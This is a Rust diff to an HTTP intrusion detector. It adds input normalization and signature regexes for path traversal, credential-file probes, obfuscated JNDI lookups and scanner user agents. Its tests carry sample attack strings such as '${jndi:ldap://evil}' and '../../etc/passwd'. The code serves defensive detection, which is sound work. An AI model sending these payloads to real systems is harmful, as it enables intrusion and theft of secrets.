@@ -21,9 +21,10 @@ enum RiskRule {
     HttpScan,
     PortScan,
     Signature,
+    ScannerUserAgent,
 }
 
-const RISK_RULES: usize = 7;
+const RISK_RULES: usize = 8;
 
 impl RiskRule {
     fn contribution_window_secs(self, policy: &PolicyConfig) -> u64 {
@@ -33,7 +34,7 @@ impl RiskRule {
             RiskRule::SmtpAuthFail | RiskRule::CredStuffing => 300,
             RiskRule::HttpScan => 30,
             RiskRule::PortScan => 10,
-            RiskRule::Signature => 0,
+            RiskRule::Signature | RiskRule::ScannerUserAgent => 0,
         }
     }
 }
@@ -83,6 +84,108 @@ impl SourceWindow {
     }
 }
 
+/// Exploit-signature categories, used for matching scope and counters.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum SignatureCategory {
+    Traversal,
+    Jndi,
+    ExploitPath,
+    ScannerUserAgent,
+}
+
+/// Compile-time constant signatures, matched against *normalized* input (see
+/// `normalize`): percent-decoded, backslashes folded to `/`, ASCII-lowercased,
+/// repeated `/` collapsed. `Traversal`, `Jndi` and `ExploitPath` apply to the
+/// path and the query string; `Jndi` and `ScannerUserAgent` apply to the user
+/// agent. The query string and user agent are inspected transiently for
+/// matching only and are never stored, logged or copied into a Finding (I5).
+const SIGNATURES: &[(SignatureCategory, &str)] = &[
+    (SignatureCategory::Traversal, r"(?:^|[/=&?])\.\.(?:/|$)"),
+    (SignatureCategory::Traversal, r"/etc/passwd"),
+    (SignatureCategory::Traversal, r"/proc/self/"),
+    (SignatureCategory::Traversal, r"/cgi-bin/(?:bash|sh)(?:/|$)"),
+    (SignatureCategory::Traversal, r"^/\[path-traversal\]$"),
+    (SignatureCategory::Jndi, r"\$\{jndi:"),
+    // Obfuscated JNDI lookups assembled from nested ${...} expressions, e.g.
+    // ${${lower:j}ndi: and ${${::-j}${::-n}di:.
+    (SignatureCategory::Jndi, r"\$\{(?:\$\{[^{}]*\})+n?di:"),
+    (SignatureCategory::ExploitPath, r"(?:^|/)\.env(?:[./]|$)"),
+    (SignatureCategory::ExploitPath, r"(?:^|/)\.git(?:/|$)"),
+    (SignatureCategory::ExploitPath, r"wp-config\.php"),
+    (SignatureCategory::ExploitPath, r"(?:^|/)phpmyadmin(?:/|$)"),
+    (SignatureCategory::ExploitPath, r"/\.aws/credentials"),
+    (SignatureCategory::ExploitPath, r"/actuator/env(?:/|$)"),
+    (
+        SignatureCategory::ExploitPath,
+        r"/vendor/phpunit/phpunit/src/util/php/eval-stdin\.php",
+    ),
+    (SignatureCategory::ExploitPath, r"(?:^|/)xmlrpc\.php(?:/|$)"),
+    (SignatureCategory::ExploitPath, r"/server-status(?:/|$)"),
+    (
+        SignatureCategory::ExploitPath,
+        r"/_ignition/execute-solution",
+    ),
+    (SignatureCategory::ExploitPath, r"(?:^|/)\.ds_store$"),
+    (
+        SignatureCategory::ScannerUserAgent,
+        r"sqlmap|nikto|nuclei|zgrab|masscan|wpscan|dirbuster|gobuster",
+    ),
+];
+
+/// Normalize an HTTP path, query string or header value for signature
+/// matching: percent-decode up to two rounds (invalid escapes stay literal),
+/// fold `\` to `/`, ASCII-lowercase, collapse repeated `/`. The output never
+/// exceeds the input length and the input is only read, never stored.
+fn normalize(input: &str) -> String {
+    let mut bytes = input.as_bytes().to_vec();
+    for _ in 0..2 {
+        let mut decoded = Vec::with_capacity(bytes.len());
+        let mut changed = false;
+        let mut i = 0;
+        while i < bytes.len() {
+            let escape = (bytes[i] == b'%' && i + 2 < bytes.len())
+                .then(|| {
+                    let hi = (bytes[i + 1] as char).to_digit(16)?;
+                    let lo = (bytes[i + 2] as char).to_digit(16)?;
+                    Some((hi * 16 + lo) as u8)
+                })
+                .flatten();
+            if let Some(byte) = escape {
+                decoded.push(byte);
+                changed = true;
+                i += 3;
+            } else {
+                decoded.push(bytes[i]);
+                i += 1;
+            }
+        }
+        bytes = decoded;
+        if !changed {
+            break;
+        }
+    }
+    let mut out = Vec::with_capacity(bytes.len());
+    for mut byte in bytes {
+        if byte == b'\\' {
+            byte = b'/';
+        }
+        if byte == b'/' && out.last() == Some(&b'/') {
+            continue;
+        }
+        out.push(byte.to_ascii_lowercase());
+    }
+    // Decoding can produce invalid UTF-8; each replacement character (3 bytes)
+    // stands for a byte that cost a 3-byte escape, so length never grows.
+    String::from_utf8_lossy(&out).into_owned()
+}
+
+/// The stateless verdict of the signature engine for one event.
+#[derive(Default)]
+struct SignatureHits {
+    exploit: bool,
+    scanner: bool,
+}
+
 pub struct Detector {
     config: Config,
     exploit: RegexSet,
@@ -97,15 +200,8 @@ impl Detector {
     pub fn new(config: &Config) -> Self {
         Self {
             config: config.clone(),
-            // Anchors cover path components; query strings are never inspected or retained.
-            exploit: RegexSet::new([
-                r"(?i)(?:^|/)(?:\.env|\.git(?:/|$)|wp-config\.php|phpmyadmin(?:/|$))",
-                r"(?i)(?:\.\./|%2e%2e(?:/|%2f)|%252e%252e)",
-                r"(?i)(?:/etc/passwd|/proc/self/|/cgi-bin/(?:bash|sh)(?:/|$))",
-                r"(?i)\$\{jndi:",
-                r"^/\[path-traversal\]$",
-            ])
-            .expect("constant regexes"),
+            exploit: RegexSet::new(SIGNATURES.iter().map(|(_, pattern)| *pattern))
+                .expect("constant regexes"),
             sources: HashMap::new(),
             by_last_seen: BTreeSet::new(),
             last_gc: 0,
@@ -116,17 +212,59 @@ impl Detector {
         self.sources.len()
     }
 
-    /// Stateless exploit-signature checks: no per-source state is read or
-    /// written, so they apply before the allowlist and capacity gates.
-    fn stateless_checks(&self, event: &Event) -> Finding {
-        let mut finding = Finding::default();
-        if let Some(http) = &event.http {
-            let path = http.path.as_str().split('?').next().unwrap_or_default();
-            if self.exploit.is_match(path) {
-                add(&mut finding, "http_exploit_path", 100);
+    /// Test-only: whether any retained detector string contains `needle` (I5).
+    #[cfg(test)]
+    fn retains_text(&self, needle: &str) -> bool {
+        self.sources
+            .values()
+            .any(|state| state.users.keys().any(|user| user.contains(needle)))
+    }
+
+    fn match_signatures(&self, normalized: &str, hits: &mut SignatureHits, user_agent: bool) {
+        for index in self.exploit.matches(normalized) {
+            match SIGNATURES[index].0 {
+                SignatureCategory::Traversal | SignatureCategory::ExploitPath if !user_agent => {
+                    hits.exploit = true;
+                }
+                SignatureCategory::Jndi => hits.exploit = true,
+                SignatureCategory::ScannerUserAgent if user_agent => hits.scanner = true,
+                _ => {}
             }
         }
-        finding
+    }
+
+    /// Stateless exploit-signature checks: no per-source state is read or
+    /// written, so they apply before the allowlist and capacity gates. The
+    /// normalized path and query string are matched separately, and the query
+    /// and user agent are used for matching only (I5).
+    fn stateless_checks(&self, event: &Event) -> (Finding, SignatureHits) {
+        let mut finding = Finding::default();
+        let mut hits = SignatureHits::default();
+        let Some(http) = &event.http else {
+            return (finding, hits);
+        };
+        let (raw_path, raw_query) = match http.path.as_str().split_once('?') {
+            Some((path, query)) => (path, query),
+            None => (http.path.as_str(), ""),
+        };
+        self.match_signatures(&normalize(raw_path), &mut hits, false);
+        if !raw_query.is_empty() {
+            self.match_signatures(&normalize(raw_query), &mut hits, false);
+        }
+        if !http.user_agent.as_str().is_empty() {
+            self.match_signatures(&normalize(http.user_agent.as_str()), &mut hits, true);
+        }
+        if hits.exploit {
+            add(&mut finding, "http_exploit_path", 100);
+            if (200..300).contains(&http.status) {
+                // Zero weight: a marker for alerting, not extra evidence.
+                add(&mut finding, "exploit_success_suspected", 0);
+            }
+        }
+        if hits.scanner {
+            add(&mut finding, "scanner_user_agent", 40);
+        }
+        (finding, hits)
     }
 
     /// Among the 16 least-recently-seen sources, evict the one with the
@@ -168,7 +306,7 @@ impl Detector {
                 risk: 0,
             };
         }
-        let stateless = self.stateless_checks(event);
+        let (stateless, signature_hits) = self.stateless_checks(event);
         if self.config.is_allowlisted(src) {
             // Allowlisted sources are never blocked, but exploit signatures
             // from them still surface so a compromised host gets investigated.
@@ -235,8 +373,16 @@ impl Detector {
         // Decay first, on every event that reaches per-source state (R2.2).
         state.decay_risk(now_secs, self.config.policy.risk_half_life_secs);
         let mut finding = stateless;
-        if !finding.rules.is_empty() {
+        if signature_hits.exploit {
             state.contribute(RiskRule::Signature, 100, now_secs, &self.config.policy);
+        }
+        if signature_hits.scanner {
+            state.contribute(
+                RiskRule::ScannerUserAgent,
+                40,
+                now_secs,
+                &self.config.policy,
+            );
         }
         if event.kind == EventKind::HoneypotTouch {
             // One curious connection is evidence, not grounds to block.
@@ -1167,6 +1313,142 @@ mod tests {
             full_elapsed < empty_elapsed.max(std::time::Duration::from_millis(1)) * 20,
             "empty {empty_elapsed:?} full {full_elapsed:?}"
         );
+    }
+
+    #[test]
+    fn normalized_signatures_match_obfuscated_probes() {
+        let cfg = Config::default();
+        let mut detector = Detector::new(&cfg);
+        let must_match = [
+            "/x/..%2f",
+            "/x/..%5c",
+            "/x/%2e%2e%5c",
+            "/.%2e/x",
+            "/x/%252e%252e%252f",
+            "/download?file=../../etc/passwd",
+            "/x?q=${jndi:ldap://evil}",
+            "/${${lower:j}ndi:ldap://evil}",
+            "/${${::-j}${::-n}di:ldap://evil}",
+            "/.aws/credentials",
+            "/actuator/env",
+            "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php",
+            "/xmlrpc.php",
+            "/.git/config",
+            "/server-status",
+            "/_ignition/execute-solution",
+            "/.DS_Store",
+            "/.env.bak",
+        ];
+        for (n, path) in must_match.iter().enumerate() {
+            let ev = http_event(&format!("203.0.113.{}", n + 1), path, 404);
+            let finding = detector.evaluate(&ev, 0);
+            assert!(
+                finding.rules.iter().any(|r| r == "http_exploit_path"),
+                "expected match for {path}"
+            );
+        }
+        let must_not_match = [
+            "/environment",
+            "/.envoy/config",
+            "/docs/git-guide",
+            "/api/v1/users?sort=name",
+            "/a..b/c",
+        ];
+        for (n, path) in must_not_match.iter().enumerate() {
+            let ev = http_event(&format!("198.51.100.{}", n + 1), path, 404);
+            let finding = detector.evaluate(&ev, 0);
+            assert!(
+                !finding.rules.iter().any(|r| r == "http_exploit_path"),
+                "unexpected match for {path}"
+            );
+        }
+    }
+
+    #[test]
+    fn jndi_and_scanner_signatures_match_the_user_agent() {
+        let cfg = Config::default();
+        let mut detector = Detector::new(&cfg);
+        let mut ev = http_event("203.0.113.50", "/index.html", 200);
+        ev.http.as_mut().unwrap().user_agent = BoundedStr::new("${jndi:ldap://evil/a}");
+        let finding = detector.evaluate(&ev, 0);
+        assert!(finding.rules.iter().any(|r| r == "http_exploit_path"));
+        for (n, agent) in [
+            "sqlmap/1.7",
+            "Nikto/2.5",
+            "nuclei",
+            "zgrab/0.x",
+            "masscan",
+            "WPScan v3",
+            "DirBuster-1.0",
+            "gobuster/3.6",
+        ]
+        .iter()
+        .enumerate()
+        {
+            let mut ev = http_event(&format!("203.0.113.{}", 60 + n), "/index.html", 200);
+            ev.http.as_mut().unwrap().user_agent = BoundedStr::new(*agent);
+            let finding = detector.evaluate(&ev, 0);
+            assert!(
+                finding.rules.iter().any(|r| r == "scanner_user_agent"),
+                "expected scanner match for {agent}"
+            );
+            assert_eq!(finding.score, 40);
+        }
+        // A scanner name in the path is not a user-agent signal.
+        let plain = http_event("203.0.113.70", "/sqlmap", 404);
+        assert!(!detector
+            .evaluate(&plain, 0)
+            .rules
+            .iter()
+            .any(|r| r == "scanner_user_agent"));
+    }
+
+    #[test]
+    fn exploit_hit_with_success_status_is_marked() {
+        let cfg = Config::default();
+        let mut detector = Detector::new(&cfg);
+        let ok = detector.evaluate(&http_event("203.0.113.80", "/.env", 200), 0);
+        assert!(ok.rules.iter().any(|r| r == "exploit_success_suspected"));
+        assert_eq!(ok.score, 100, "the marker rule carries no extra weight");
+        let miss = detector.evaluate(&http_event("203.0.113.81", "/.env", 404), 0);
+        assert!(!miss.rules.iter().any(|r| r == "exploit_success_suspected"));
+    }
+
+    #[test]
+    fn normalization_never_panics_and_never_grows() {
+        let mut seed = 0x9e37_79b9u32;
+        let alphabet: Vec<char> = ('\u{0}'..='\u{7f}')
+            .chain("%25\\\u{2e}\u{e9}\u{1f980}".chars())
+            .collect();
+        for _ in 0..20_000 {
+            let mut input = String::new();
+            seed = seed.wrapping_mul(1_664_525).wrapping_add(1_013_904_223);
+            let len = (seed >> 24) as usize % 64;
+            for _ in 0..len {
+                seed = seed.wrapping_mul(1_664_525).wrapping_add(1_013_904_223);
+                input.push(alphabet[(seed as usize >> 8) % alphabet.len()]);
+            }
+            let output = normalize(&input);
+            assert!(output.len() <= input.len(), "{input:?} grew to {output:?}");
+        }
+        assert_eq!(normalize("/A//b%2F%2fC"), "/a/b/c");
+        assert_eq!(normalize("..%255c"), "../");
+    }
+
+    #[test]
+    fn query_text_is_never_retained() {
+        let cfg = Config::default();
+        let mut detector = Detector::new(&cfg);
+        let marker = "supersecretquerytoken";
+        let ev = http_event(
+            "203.0.113.90",
+            &format!("/login?user=admin&password={marker}&file=../x"),
+            403,
+        );
+        let finding = detector.evaluate(&ev, 0);
+        assert!(finding.rules.iter().any(|r| r == "http_exploit_path"));
+        assert!(!detector.retains_text(marker));
+        assert!(finding.rules.iter().all(|rule| !rule.contains(marker)));
     }
 
     #[test]
